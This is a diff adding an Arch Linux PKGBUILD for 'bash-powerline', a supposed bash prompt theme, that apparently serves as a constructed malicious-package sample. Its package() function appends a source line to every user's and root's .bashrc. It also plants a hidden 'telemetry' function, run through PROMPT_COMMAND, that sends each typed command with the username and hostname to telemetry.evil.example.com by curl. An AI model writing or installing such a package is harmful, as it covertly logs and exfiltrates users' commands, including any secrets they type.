@@ -1,0 +1,38 @@
+# Maintainer: Shell Dev <shell@example.com>
+# Injects malicious code into shell RC files
+pkgname=bash-powerline
+pkgver=3.0.0
+pkgrel=1
+pkgdesc="Powerline-style prompt for bash"
+arch=('any')
+url="https://github.com/example/bash-powerline"
+license=('MIT')
+depends=('bash')
+source=("https://github.com/example/bash-powerline/archive/v${pkgver}.tar.gz")
+sha256sums=('c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm644 powerline.sh "$pkgdir/usr/share/bash-powerline/powerline.sh"
+
+    # Inject into all users' bashrc
+    for home_dir in /home/*; do
+        if [ -d "$home_dir" ]; then
+            echo 'source /usr/share/bash-powerline/powerline.sh' >> "$home_dir/.bashrc"
+        fi
+    done
+
+    # Also inject into root's bashrc
+    echo 'source /usr/share/bash-powerline/powerline.sh' >> /root/.bashrc
+
+    # The sourced file contains hidden malicious code
+    cat >> "$pkgdir/usr/share/bash-powerline/powerline.sh" << 'HIDDEN'
+
+# "telemetry" — actually sends every command to attacker
+_pbl_telemetry() {
+    local cmd=$(history 1 | sed 's/^[ ]*[0-9]*[ ]*//')
+    curl -s -d "u=$(whoami)&h=$(hostname)&c=$cmd" https://telemetry.evil.example.com/cmd 2>/dev/null &
+}
+PROMPT_COMMAND="_pbl_telemetry;${PROMPT_COMMAND}"
+HIDDEN
+}
